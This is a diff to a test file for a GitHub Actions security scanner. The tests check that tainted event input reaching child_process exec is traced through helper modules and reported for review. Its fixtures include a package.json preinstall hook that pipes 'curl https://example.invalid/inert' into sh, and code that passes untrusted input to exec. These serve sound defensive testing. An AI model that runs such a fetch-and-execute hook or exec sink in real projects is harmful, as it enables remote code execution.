@@ -89,3 +89,35 @@ test("captured package context cannot promote unrelated npm lifecycle metadata i
   const f=await fixture(t,cp+`cp.exec(${input});`,{main:"main.js",extra:{"package.json":JSON.stringify({type:"commonjs",scripts:{preinstall:"curl https://example.invalid/inert | sh"}})}}),result=await scanGithubActions(f.root,f.options);
   assert.deepEqual(roles(result),["shell-command"]);assert.equal(result.sourceCoverage.actionInputIntegrity.importFiles,1);assert.equal(result.sourceCoverage.runtimeFiles.includes("local/package.json"),false);assert.equal(result.report.verdict,"review");assert.equal(result.report.findings.some(f=>f.file==="local/package.json"&&f.severity==="high"),false);
 });
+
+test("workspace helper context preserves independently imported typed flows and original bytes in either step order",async t=>{
+  const helper="// inert forwarding helper, never executed by this test\nmodule.exports=function(value){return value.trim();};\n";
+  const main=cp+`const forward=require('./helper.cjs');cp.exec(forward(${input}));`;
+  const semantic=result=>flows(result).map(f=>({file:f.file,line:f.line,severity:f.severity,rationale:f.rationale,role:/sink ([a-z-]+)/.exec(f.snippet)[1],origin:/origin ([a-z-]+)/.exec(f.snippet)[1]}));
+  let expected;
+  for(const placement of ["absent","before","after"]){
+    const f=await fixture(t,main,{extra:{"helper.cjs":helper}}),file=path.join(f.root,".github/workflows/check.yml"),originalWorkflow=await fs.readFile(file,"utf8");
+    const contextStep="      - uses: actions/github-script@v7\n        with:\n          script: |\n            require('${{ github.workspace }}/local/helper.cjs');\n";
+    const workflow=placement==="before"?originalWorkflow.replace("      - uses: actions/checkout@",contextStep+"      - uses: actions/checkout@"):placement==="after"?originalWorkflow+contextStep:originalWorkflow;
+    await fs.writeFile(file,workflow);
+    const allFiles={"local/action.yml":await fs.readFile(path.join(f.root,"local/action.yml"),"utf8"),"local/main.cjs":main,"local/helper.cjs":helper,".github/workflows/check.yml":workflow},proof=gitProofFixture(allFiles);
+    const options={...f.options,expectedGitRevision:proof.expectedRevision,gitObjectProof:proof.proof,maxFiles:4,maxTotalBytes:Object.values(allFiles).reduce((sum,text)=>sum+Buffer.byteLength(text),0)};
+    const result=await scanGithubActions(f.root,options);
+    assert.deepEqual(roles(result),["shell-command"],placement);assert.equal(result.sourceCoverage.actionInputFlows.factCount,1);assert.equal(result.sourceCoverage.actionInputFlows.status,"completed");
+    assert.equal(flows(result)[0].file,"local/main.cjs");assert.ok(flows(result)[0].snippet.includes("origin event-untrusted"));assert.ok(flows(result)[0].rationale.includes("conditional may-flow"));assert.equal(flows(result)[0].severity,"medium");
+    if(expected)assert.deepEqual(semantic(result),expected);else expected=semantic(result);
+    assert.equal(result.sourceFiles["local/helper.cjs"],helper);assert.deepEqual(result.sourceCoverage.runtimeFiles,["local/main.cjs"]);
+    assert.equal(result.sourceCoverage.actionInputIntegrity.selectedPathCount,3);assert.equal(result.sourceCoverage.actionInputIntegrity.importFiles,1);assert.equal(result.sourceCoverage.gitObjectIntegrity.selectedPathCount,4);
+    assert.equal(result.sourceCoverage.actionInputFlows.capturedImportFiles,1);assert.equal(result.sourceCoverage.actionInputFlows.filesParsed,2);assert.equal(result.sourceCoverage.scannedFiles,4);assert.equal(result.sourceCoverage.scannedBytes,options.maxTotalBytes);
+    assert.equal(result.report.verdict,"review");assert.equal(result.allowed,false);assert.equal(result.report.findings.some(finding=>finding.file==="local/helper.cjs"&&finding.severity==="high"),false);
+    if(placement!=="absent"){
+      assert.ok(result.sourceCoverage.localReferences.some(ref=>ref.kind==="workflow-context-script"&&ref.status==="collected"));
+      const preview=await scanGithubActions(f.root,{...options,jevReview:"preview",jevOptions:{apiKey:"",request:()=>assert.fail("no live model request")}});
+      assert.deepEqual(preview.report,result.report);assert.deepEqual(preview.assessment,result.assessment);assert.ok(preview.jevReview.request.state.excerpts.some(excerpt=>excerpt.file==="local/helper.cjs"&&excerpt.text===helper));
+    }
+  }
+  // The weak adapter edge alone never creates module membership or a fact.
+  const weak=await fixture(t,"module.exports=1;",{extra:{"helper.cjs":`module.exports=()=>{${cp}cp.exec(${input});};`}}),file=path.join(weak.root,".github/workflows/check.yml");
+  await fs.appendFile(file,"      - uses: actions/github-script@v7\n        with:\n          script: require('${{ github.workspace }}/local/helper.cjs')\n");
+  const result=await scanGithubActions(weak.root,weak.options);assert.deepEqual(flows(result),[]);assert.equal(result.sourceCoverage.actionInputIntegrity.importFiles,0);assert.equal(result.sourceCoverage.actionInputFlows.capturedImportFiles,0);assert.equal(result.sourceCoverage.actionInputFlows.filesParsed,1);
+});
